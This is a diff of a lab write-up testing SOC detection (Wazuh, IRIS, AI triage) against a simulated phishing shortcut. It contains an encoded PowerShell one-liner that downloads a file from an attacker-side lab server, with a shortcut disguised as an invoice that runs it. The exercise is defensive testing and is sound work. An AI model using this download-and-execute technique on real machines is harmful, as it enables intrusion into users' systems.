@@ -22,7 +22,9 @@ echo -n 'iwr -useb http://192.168.2.84:8000/b.txt -o $env:TEMP\b.txt;whoami' | i
 python3 -m http.server 8000
 ```
 
-On WS01, a shortcut (`.lnk`) whose target is `powershell.exe -enc <that Base64>`. The user double-clicks it.
+On WS01, a shortcut (`.lnk`) named like an invoice, whose target is `powershell.exe -enc <that Base64>`. The user double-clicks it.
+
+![The shortcut's Properties: the Target ends in the Base64 command](images/003-1-shortcut.png)
 
 ## Run 1: what the SOC saw (built-in rules only)
 
@@ -58,7 +60,22 @@ The AI triage also gained a code-checked fact: when Explorer or Office starts a 
 
 AI triage on #2665: benign true positive (exercise B), Medium, closed, with T1204.002, T1059.001 and T1027.
 
-Screenshots: TODO (the shortcut's target field, Kali's `GET /b.txt`, the Wazuh 100311 event, IRIS #2665 with the triage comment, the Telegram notice).
+The Telegram notice, right after a 92213 from the first run:
+
+![Telegram: rule 100311, level 12, on WS01](images/003-6-telegram.jpg)
+
+The Wazuh event: Sysmon event 1, `powershell.exe -enc …` with `explorer.exe` as the parent, run as a lab domain user.
+
+![Wazuh document for rule 100311](images/003-2-wazuh-100311.png)
+
+The alert in IRIS, with the rule's MITRE tags and the full Sysmon log:
+
+![IRIS alert #2665](images/003-3-iris-alert.png)
+
+The Tier 1 triage comment on the alert, from the local model in 21 seconds. The exercise declaration let it match "Exercise B", and the routing policy lowered the severity from High to Medium:
+
+![Triage comment, part 1](images/003-4-iris-triage-1.png)
+![Triage comment, part 2: pivot queries, policy corrections and handoff state](images/003-5-iris-triage-2.png)
 
 ## Findings
 
@@ -66,6 +83,7 @@ Screenshots: TODO (the shortcut's target field, Kali's `GET /b.txt`, the Wazuh 1
 | --- | --- | --- |
 | Process creation is level 0 by default | User-launched malware goes unnoticed | Fixed: rules 100310/100311 |
 | PowerShell's policy-test file alerts at level 15 | Noise that looks critical | Open: a candidate for a lower level |
+| The triage table still shows the model's severity (High) above the policy's correction (Medium), and labels a local time as UTC | Confusing to read | Open: fix in soc-agents |
 | WS01 can reach Kali through an allow rule | A path out of the Lab VLAN | Accepted for exercises; paused otherwise |
 
 ## Next
